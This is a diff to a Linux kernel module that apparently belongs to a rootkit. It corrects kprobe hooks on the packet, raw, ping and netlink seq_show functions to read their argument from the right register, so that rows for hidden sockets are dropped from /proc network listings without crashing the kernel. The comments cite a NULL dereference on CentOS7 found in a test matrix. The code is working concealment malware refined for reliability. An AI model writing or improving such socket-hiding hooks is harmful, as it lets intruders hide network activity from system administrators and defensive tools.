@@ -1302,13 +1302,16 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
         return 0;
     return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
-/* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in dx. Skip the
- * original for a hidden-socket inode so the row is never rendered.
- * Same hlist_node-vs-sock distinction as the ftrace variant: af_packet
- * passes &sk->sk_node, so derive the sock with hlist_entry first. */
+/* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in si (arg 2 of
+ * seq_show(seq, v); reading dx read garbage and packet_sock_hidden
+ * dereferenced it — kernel NULL deref on CentOS7 3.10, matrix
+ * ba33cd5 cell 6). Skip the original for a hidden-socket inode so the
+ * row is never rendered. Same hlist_node-vs-sock distinction as the
+ * ftrace variant: af_packet passes &sk->sk_node, so derive the sock
+ * with hlist_entry first. */
 static int hook_packet_seq_show_kp(struct pt_regs *regs)
 {
-    void *v = (void *)regs->dx;
+    void *v = (void *)regs->si;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
         (unsigned long)v < PAGE_SIZE)
@@ -1319,7 +1322,7 @@ static int hook_packet_seq_show_kp(struct pt_regs *regs)
 }
 static int hook_raw_seq_show_kp(struct pt_regs *regs)
 {
-    void *v = (void *)regs->dx;
+    void *v = (void *)regs->si;
     struct sock *sk = v;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
@@ -1327,11 +1330,12 @@ static int hook_raw_seq_show_kp(struct pt_regs *regs)
         return 0;
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
-/* KP-P3 kprobe backend: ping_v4/v6_seq_show(seq, v) — v in dx, a struct
- * sock * (ping_get_idx/ping_get_next return the sock directly). */
+/* KP-P3 kprobe backend: ping_v4/v6_seq_show(seq, v) — v in si (arg 2),
+ * a struct sock * (ping_get_idx/ping_get_next return the sock
+ * directly). dx was garbage: packet_sock_hidden dereferenced it. */
 static int hook_icmp_seq_show_kp(struct pt_regs *regs)
 {
-    void *v = (void *)regs->dx;
+    void *v = (void *)regs->si;
     struct sock *sk = v;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
@@ -1339,10 +1343,12 @@ static int hook_icmp_seq_show_kp(struct pt_regs *regs)
         return 0;
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
-/* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in dx. */
+/* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in si (arg 2).
+ * dx was garbage: packet_sock_hidden dereferenced it — kernel NULL
+ * deref at 0x19 on CentOS7 3.10 (matrix ba33cd5 cell 6, serial log). */
 static int hook_netlink_seq_show_kp(struct pt_regs *regs)
 {
-    void *v = (void *)regs->dx;
+    void *v = (void *)regs->si;
     struct sock *sk = v;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
